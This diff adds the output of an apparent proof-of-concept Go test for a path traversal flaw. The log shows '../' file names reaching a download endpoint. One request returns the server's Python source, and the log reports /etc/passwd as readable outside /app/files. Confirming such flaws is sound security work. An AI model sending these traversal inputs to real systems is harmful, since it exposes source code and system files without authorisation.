@@ -1,0 +1,8 @@
+=== RUN   TestPathTraversalDownload
+    path_traversal_test.go:37: source candidate ../app.py: status=404 body-prefix="Cannot read ../app.py: [Errno 2] No such file or directory: '/app/files/../app.p"
+    path_traversal_test.go:37: source candidate ../main.py: status=404 body-prefix="Cannot read ../main.py: [Errno 2] No such file or directory: '/app/files/../main"
+    path_traversal_test.go:37: source candidate ../server.py: status=200 body-prefix="#!/usr/bin/env python3\n\nimport html\nimport os\nimport sqlite3\nimport subprocess\ni"
+    path_traversal_test.go:44: Path traversal confirmed: /etc/passwd readable outside /app/files
+--- PASS: TestPathTraversalDownload (0.00s)
+PASS
+ok  	reproducer/poc	0.006s
